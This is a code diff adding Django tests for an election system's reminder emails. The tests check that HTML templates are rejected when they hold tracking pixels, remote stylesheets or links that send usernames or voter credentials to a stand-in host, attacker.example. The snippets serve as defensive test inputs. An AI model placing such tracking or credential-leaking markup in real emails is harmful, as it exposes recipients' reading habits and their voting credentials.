@@ -23,6 +23,7 @@ from core.models import (
     ExclusionGroup,
     ExclusionGroupCandidate,
     FreeIPAPermissionGrant,
+    MailRun,
     Membership,
     MembershipType,
     MembershipTypeCategory,
@@ -1615,6 +1616,41 @@ class ElectionsApiTests(TestCase):
         self.assertEqual(response.status_code, 400)
         self.assertFalse(json.loads(response.content)["ok"])
         send_mock.assert_not_called()
+
+    def test_reminder_templates_that_could_report_who_opened_them_are_rejected(self) -> None:
+        # A remote image (or a credential in a link) tells the sender which pending voters read the mail.
+        election = self._election_with_voters(voters=["alice", "bob"])
+
+        for html_template in (
+            '<img src="https://attacker.example/?u={{ username }}">',
+            '<p style="background: url(https://attacker.example/x.png)">Hi</p>',
+            '<link rel="stylesheet" href="https://attacker.example/x.css">',
+            '<a href="https://attacker.example/?c={{ credential_public_id }}">vote</a>',
+        ):
+            with self.subTest(html_template=html_template):
+                response, send_mock = self._post_pending_voter_reminder(
+                    election=election,
+                    data={"pending_voters_only": True, "html_template": html_template},
+                )
+
+                self.assertEqual(response.status_code, 400)
+                self.assertFalse(json.loads(response.content)["ok"])
+                send_mock.assert_not_called()
+        self.assertFalse(MailRun.objects.exists())
+
+    def test_reminder_may_show_the_credential_and_link_to_the_vote_page(self) -> None:
+        election = self._election_with_voters(voters=["alice", "bob"])
+
+        response, send_mock = self._post_pending_voter_reminder(
+            election=election,
+            data={
+                "pending_voters_only": True,
+                "html_template": '<p>{{ username }}: {{ credential_public_id }}</p><a href="{{ vote_url }}">vote</a>',
+            },
+        )
+
+        self.assertEqual(response.status_code, 200)
+        self.assertEqual(send_mock.call_count, 2)
 
     def test_election_send_mail_credentials_api_pending_voters_only_requires_open_election(self) -> None:
         election = self._election_with_voters(voters=["alice", "bob"], status=Election.Status.closed)
